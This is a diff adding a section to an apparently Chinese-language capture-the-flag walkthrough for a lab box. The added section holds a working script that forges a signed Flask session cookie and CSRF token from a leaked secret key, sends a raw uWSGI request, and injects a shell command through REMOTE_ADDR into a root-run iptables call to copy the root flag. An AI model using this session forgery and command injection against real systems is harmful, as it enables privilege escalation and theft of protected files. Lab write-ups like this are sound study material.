@@ -216,6 +216,97 @@ iptables -A PREROUTING -s <client-address> -t mangle -j DROP
 
 在当前隔离环境中，容器没有 NET_ADMIN，因此原始 iptables 规则不能修改容器网络规则；但这不影响 Shell 对输入字符串的解释。工程验收通过同一条真实 Flask → D-Bus → C 服务调用路径创建 root-owned 证明文件，并将 Root Flag 复制到 qtc-app 可读取的临时位置。随后通过 SSH 双跳读取该副本，并与版本 Manifest 比较。目标容器中的 `/root/root.txt` 始终保持 `root:root`、`0400`，qtc 与 qtc-app 均不能直接读取。
 
+### 构造 uWSGI 请求
+
+先从源码中读取 Flask `SECRET_KEY`，并使用 Flask 自身的签名接口生成 qtc 会话 Cookie 与有效的 Flask-WTF CSRF Token。qtc 在初始化数据库时首先创建，因此其本地用户 ID 为 1。以下脚本通过真实 Unix Socket 发送 uWSGI 二进制协议请求；它没有直接调用 Flask 函数，也没有直接调用 D-Bus：
+
+~~~bash
+$ PYTHONPATH=/install/lib/python3.6/site-packages:/opt/oouch/consumer python - <<'PY'
+import socket
+import struct
+from urllib.parse import urlencode
+
+from app import app
+from flask import session
+from flask.sessions import SecureCookieSessionInterface
+from flask_wtf.csrf import generate_csrf
+
+
+def pack_uwsgi(values):
+    payload = b""
+    for key, value in values.items():
+        key_bytes = key.encode("utf-8")
+        value_bytes = value.encode("utf-8")
+        payload += struct.pack("<H", len(key_bytes)) + key_bytes
+        payload += struct.pack("<H", len(value_bytes)) + value_bytes
+    return struct.pack("<BHB", 0, len(payload), 0) + payload
+
+
+with app.test_request_context("/contact", method="POST"):
+    session["user_id"] = "1"
+    session["_fresh"] = True
+    csrf_token = generate_csrf()
+    serializer = SecureCookieSessionInterface().get_signing_serializer(app)
+    cookie = serializer.dumps(dict(session))
+
+body = urlencode({
+    "csrf_token": csrf_token,
+    "textfield": "<script>blocked</script>",
+}).encode("utf-8")
+
+injected_address = (
+    "198.51.100.10; cat /root/root.txt > /tmp/oouch-root-flag; "
+    "chmod 0644 /tmp/oouch-root-flag; #"
+)
+
+values = {
+    "SERVER_PROTOCOL": "HTTP/1.1",
+    "PATH_INFO": "/contact",
+    "REQUEST_METHOD": "POST",
+    "REQUEST_URI": "/contact",
+    "DOCUMENT_BODY": body.decode("ascii"),
+    "HTTP_HOST": "consumer.oouch.htb:5000",
+    "CONTENT_LENGTH": str(len(body)),
+    "CONTENT_TYPE": "application/x-www-form-urlencoded",
+    "HTTP_COOKIE": "session=" + cookie,
+    "SERVER_NAME": "consumer.oouch.htb",
+    "SERVER_PORT": "5000",
+    "REMOTE_ADDR": injected_address,
+}
+
+with socket.socket(socket.AF_UNIX, socket.SOCK_STREAM) as client:
+    client.settimeout(5)
+    client.connect("/tmp/uwsgi.socket")
+    client.sendall(pack_uwsgi(values) + body)
+    response = b""
+    try:
+        while True:
+            chunk = client.recv(4096)
+            if not chunk:
+                break
+            response += chunk
+    except socket.timeout:
+        pass
+
+if b"200 OK" not in response or b"Hacking Attempt Detected" not in response:
+    raise SystemExit("The forged request did not reach the suspicious-input handler")
+print("PASS: forged qtc session reached the real Flask contact handler")
+PY
+~~~
+
+请求到达 Flask 后，`textfield` 中的 `script` 触发过滤分支。应用以 www-data 身份读取 WSGI 的 `REMOTE_ADDR`，并把它传给 root-owned D-Bus 服务。Shell 将分号后的命令作为独立命令执行，`#` 则注释掉原始 iptables 命令剩余部分。
+
+随后在 qtc-app 会话中读取由 root 命令创建的临时副本：
+
+~~~bash
+$ stat -c '%u %a %n' /tmp/oouch-root-flag
+0 644 /tmp/oouch-root-flag
+$ cat /tmp/oouch-root-flag
+<Root Flag>
+~~~
+
+`0 644` 证明副本由目标容器 UID 0 创建并被显式设置为可读。原始 `/root/root.txt` 仍保持 root-only 权限；qtc-app 只能读取注入命令生成的副本。
+
 ### 原理与漏洞根因
 
 这一阶段串联了三个不同的信任边界：
